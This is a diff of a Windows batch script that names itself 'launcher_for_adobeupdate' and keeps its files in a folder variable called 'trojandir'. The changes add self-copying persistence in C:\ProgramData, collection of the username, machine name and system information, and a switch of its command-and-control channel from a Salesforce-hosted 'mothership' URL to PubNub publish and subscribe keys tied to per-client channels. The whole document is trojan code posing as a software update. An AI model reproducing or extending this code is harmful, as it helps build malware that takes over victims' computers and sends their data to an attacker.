@@ -1,8 +1,18 @@
 echo %random% > tpl_launch_%random%
 
 SET script_version=launcher_for_adobeupdate
+SET scriptfpath=%~f0
+SET scriptfname=%~nx0
 
 SET "trojandir=C:\ProgramData\uwjh"
+
+IF NOT EXIST %trojandir% (
+    mkdir %trojandir%
+)
+
+IF NOT EXIST %trojandir%\%scriptfname% (
+    copy /Y %scriptfpath% %trojandir%\%scriptfname%
+)
 
 cd /d %trojandir%
 
@@ -26,6 +36,8 @@ echo %USERNAME% > %trojandir%\username
 SET /P tusername=<%trojandir%\username
 set "tusername=%tusername: =%"
 
+REM powershell.exe -Command "Write-Host "$env:COMPUTERNAME\$env:USERNAME""
+
 IF "%tusername%"=="" (
     wmic computersystem get username | findstr /v UserName > %trojandir%\username
     set /p tusername=<%trojandir%\username
@@ -43,6 +55,14 @@ IF "%machinename%"=="" (
 )
 
 set "machinename=%machinename: =%"
+
+where systeminfo >nul 2>&1
+if %errorlevel% equ 0 (
+    echo systeminfo exists!
+    REM Run your systeminfo command here
+) else (
+    echo systeminfo was not found.
+)
 
 IF "%machinename%"=="" (
 
@@ -75,9 +95,13 @@ REM TODO script md5 calculation
 SET pingdelaytime=3
 SET pingdelaytimemax=60
 
-REM --- read/write mothership
+REM --- read/write pubnub config
 
-set "mothership=https://orgfarm-bd12a2161b-dev-ed.develop.my.salesforce-sites.com/services/apexrest/StorageVault"
+set PublishKey=pub-c-bd83b994-1964-4760-9bf2-142ceadf7f66
+set SubscribeKey=sub-c-62ba6c3d-b786-4be3-a033-e472ab227774
+set pub_channel=clientid_%clientid%_bat_client
+set UUID=pscdp.relay.pubnub.ps1
+set baseUrl=ps.pndsn.com
 
 IF EXIST %trojandir%\mothership (
     SET /P mothership=<%trojandir%\mothership
